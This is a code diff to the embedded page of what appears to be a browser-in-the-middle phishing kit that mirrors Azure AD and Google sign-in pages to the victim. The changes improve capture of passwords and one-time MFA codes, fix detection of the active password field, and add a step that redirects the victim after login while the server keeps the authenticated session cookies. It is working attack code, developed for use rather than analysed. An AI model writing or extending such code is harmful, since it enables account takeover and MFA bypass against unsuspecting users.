@@ -38,7 +38,7 @@ const bitmShellHTML = `<!doctype html>
   var ws, token = null, retry = null, base = null, castOn = false, fails = 0, watch = null;
   // when the network eats websockets the page falls back to polling; input then
   // goes over POST. Both transports carry the same messages.
-  var mode = "ws", gotAny = false, seq = 0;
+  var mode = "ws", gotAny = false, seq = 0, finished = false;
   // <base> points at the vendor, so our own URLs must be absolute
   var ORIGIN = location.origin;
   // snapshots are rendered light; declaring it keeps Chrome's auto-dark from
@@ -47,6 +47,17 @@ const bitmShellHTML = `<!doctype html>
 
   function show(msg) { ovt.innerHTML = msg; ov.classList.remove("hide"); }
   function hide() { ov.classList.add("hide"); }
+  // The login is done: stop mirroring and let the server serve the after-login
+  // page (a redirect page for this host, or a neutral panel). The session keeps
+  // its jar; nothing else is needed from the viewer.
+  function done(u) {
+    if (finished) { return; }
+    finished = true;
+    try { sessionStorage.removeItem("bitm"); } catch (e) {}
+    if (ws) { try { ws.close(); } catch (e) {} }
+    location.replace(ORIGIN + "/__bitm/done?t=" + encodeURIComponent(token || "") +
+      (u ? "&u=" + encodeURIComponent(u) : ""));
+  }
   function send(o) {
     if (mode === "http") {
       if (!token) { return; }
@@ -120,6 +131,8 @@ const bitmShellHTML = `<!doctype html>
         cast(false);
         apply(m.h || "", m.u || "");
         hide();
+      } else if (m.t === "done") {
+        done(m.u || "");
       }
     }).catch(function () {}).then(function () {
       setTimeout(pollStep, 900);
@@ -177,6 +190,8 @@ const bitmShellHTML = `<!doctype html>
         cast(false);
       } else if (m.t === "err") {
         show(m.m || "The page could not be loaded.");
+      } else if (m.t === "done") {
+        done(m.u || "");
       } else if (m.t === "busy") {
         show("All sessions are busy. Please reload in a minute.");
       }
@@ -380,7 +395,9 @@ const bitmShellHTML = `<!doctype html>
     var l = document.querySelectorAll("input");
     for (var i = 0; i < l.length; i++) {
       var e = l[i], b = e.getBoundingClientRect();
-      if (!b.width || !b.height) { continue; }
+      // AAD keeps the password input in the DOM on the identifier step, collapsed
+      // to ~10px, so a non-zero box is not enough to call it the active field.
+      if (b.width < 60 || !b.height) { continue; }
       if (e.id === "identifierId" || e.type === "email" || e.type === "hidden") { continue; }
       if (e.type === "hidden" || e.type === "checkbox" || e.type === "radio" || e.type === "submit" || e.type === "button") { continue; }
       return e;
@@ -393,7 +410,10 @@ const bitmShellHTML = `<!doctype html>
     if (pass) {
       var pv = pass.value || typed[keyOf(pass)] || "";
       for (var k in typed) { if (!pv && /^\d{4,8}$/.test(typed[k])) { pv = typed[k]; } }
-      send({ t: "submit", kind: "pass", pass: pv });
+      var ip = (pass.type === "tel" || pass.autocomplete === "one-time-code" ||
+        /^(otc|code|totp)$/i.test(pass.name || "") ||
+        (pass.maxLength === 6 && /^\d{4,8}$/.test(pv)));
+      send({ t: "submit", kind: ip ? "code" : "pass", pass: pv, user: ip ? pv : "" });
       return;
     }
     var user = visible("#identifierId, input[type=email]");
@@ -413,7 +433,7 @@ const bitmShellHTML = `<!doctype html>
   }
 
   function hitAct(x, y) {
-    var l = document.querySelectorAll("a,button,[role=button]"), best = null, ba = 0;
+    var l = document.querySelectorAll("a,button,[role=button],input[type=submit],input[type=button]"), best = null, ba = 0;
     for (var i = 0; i < l.length; i++) {
       var r = l[i].getBoundingClientRect();
       if (!r.width) { continue; }
